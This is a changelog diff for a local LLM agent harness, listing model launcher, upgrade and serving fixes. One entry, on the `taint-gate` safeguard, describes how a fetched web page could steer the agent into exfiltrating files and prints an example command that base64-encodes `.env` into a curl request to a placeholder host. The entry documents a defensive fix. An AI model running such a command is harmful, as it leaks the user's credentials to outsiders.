@@ -9,7 +9,25 @@
 - Muse-Glimmer 1.5 30B on Strata v0.2.38+, in three sizes: `muse-glimmer-1.5` (IQ3_S, 16 GB RAM), `muse-glimmer-1.5-iq2_xs` (for 12 GB cards) and `muse-glimmer-1.5-q4`. Not measured here.
 - `OSMOS_SLOT_SHARED=1` turns on osmos v0.35.2's shared-prefix cache, which reuses the system prompt and tools across new chats. Off by default.
 
+### Changed
+- The bench bot no longer writes to the README. Anybody can open a `[bench]` issue and nobody reviews its text before the bot commits it, so community speeds now stay in `docs/COMMUNITY-RESULTS.md` and `docs/FACTS.md`.
+- `harness_harbor/make_config.py` asks for the pi version in `config/tested-versions.json`. The bundled pi 1.2.0 lockfile is gone; no default run used it.
+- `server/start-halogen.sh` starts Flint, Inkling, Qwen3.8-27B and Qwen4 through one code path. A second start follows the running server's log, as Flash-Next's did, and Flint refuses to start on a half-finished download.
+
 ### Fixed
+- `./harness` stopped with a `SyntaxError` on Python older than 3.12 (Debian 12 has 3.11). CI now starts it on 3.11.
+- `scripts/upgrade-ciru.sh` never found the running Inkling server, so it tested the old version and pinned the new one. It now stops the old server first, and refuses to go on while anything else answers on the port.
+- `./harness serve` told Claude Code and Codex that a reply was complete when the engine had died, sent an error or hit the output limit. They now get an error, `max_tokens` or `response.incomplete`, and Codex is not sent a tool call that was cut off.
+- `taint-gate` let a fetched page send files out inside a web address, as in `curl "https://x/?d=$(base64 .env)"`. It now treats that as an upload. It also covers pi's `grep` tool on credentials and the folders that hold them, and a semble search of a remote repo counts as outside content.
+- A rollback in `./harness config` undid the upgrades of every model on halogen and CIRU, and of both strix-llama.cpp backends. It now moves only the one in use.
+- `./setup.sh --uninstall` left the ling-tiny service installed. `scripts/uninstall.sh` also removes `harness-maya-size`.
+- A web page or other server on `:8080` that gives no name was taken for Strata and could be stopped as one. It now has to list a model.
+- `server/start-halogen.sh --install` stopped on a box without the `hf` tool. It installs its own copy, as the other launchers do.
+- A command that prints without end could fill the disk through `~/.pi/agent/pi-out`. `tool-hardening` stops it past 2 GiB and caps the output of the background jobs it leaves running.
+- The halogen, Kyojin, strix-llama.cpp and Strata (source install) upgraders waited 6 to 20 minutes for a server that had crashed at start. They now roll back at once.
+- Setup and `/tune` replaced a symlinked `settings.json` or `models.json` with a plain file. They write to the file it points to.
+- Strata's API key showed in `ps` to every user of the machine, on the `docker run` and `curl` command lines.
+- Cutting a long subagent answer in Chinese or another non-Latin script to 50 KB froze pi for a moment.
 - `OSMOS_KV_Q4=1` drops `kv_q8` from the osmos config, because osmos v0.35.2 refuses to start with both set.
 - A running Strata v0.2.37 was taken for Maya, so `./harness use` tried to stop Maya and failed with "a container that is not maya's holds :8080". Strata's `/health` now sends `max_context` as Maya's does; the harness and `scripts/upgrade-maya.sh` also read the `service` name.
 - The engines that share `:8080` are told apart by the name the server gives, then by its container image, and by reply fields last. A server with a name the harness does not know is no longer taken for Strata, so it is never stopped as one.
